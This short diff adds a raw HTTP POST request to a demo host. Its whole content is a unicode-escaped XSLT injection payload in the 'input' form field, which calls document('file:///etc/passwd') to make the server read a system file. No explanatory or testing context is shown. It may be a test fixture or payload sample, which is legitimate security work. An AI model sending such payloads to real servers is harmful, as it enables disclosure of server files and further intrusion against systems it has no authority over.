@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 98
+Connection: close
+
+input=\u003Cxsl:apply-templates select=\u0022document(\u0027file:///etc/passwd\u0027)\u0022/\u003E
